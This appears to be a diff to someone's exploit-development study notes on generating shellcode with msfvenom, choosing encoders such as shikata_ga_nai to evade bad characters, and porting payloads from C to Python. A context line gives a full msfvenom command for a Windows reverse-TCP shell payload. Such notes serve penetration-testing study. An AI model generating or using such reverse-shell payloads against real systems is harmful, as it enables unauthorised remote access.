@@ -91,6 +91,12 @@ both Read (R) and Executable (E) permissions.
 Use msfvenom to generate shellcode
 * See sample msfvenom
 * Can use Encoder: x86/alpha_upper to avoid invalid characters in shell code (bigger size payload, btw)
+* **shikata_ga_nai seems to work in C only.** 
+![image](https://user-images.githubusercontent.com/55306768/70420101-7b597480-1a99-11ea-8c96-a30f7a54fb6b.png)
+
+* To copy C payload to python version if required.
+![image](https://user-images.githubusercontent.com/55306768/70420125-8ad8bd80-1a99-11ea-8dad-31baab2c2622.png)
+
 
 Sample msfvenom with Unstaged payload ( so can use nc to listen)
 * In Perl: `msfvenom -p windows/shell_reverse_tcp -e x86/shikata_ga_nai -b "\x00\x0a\x0d" EXITFUNC=seh LPORT=4444 -f perl `
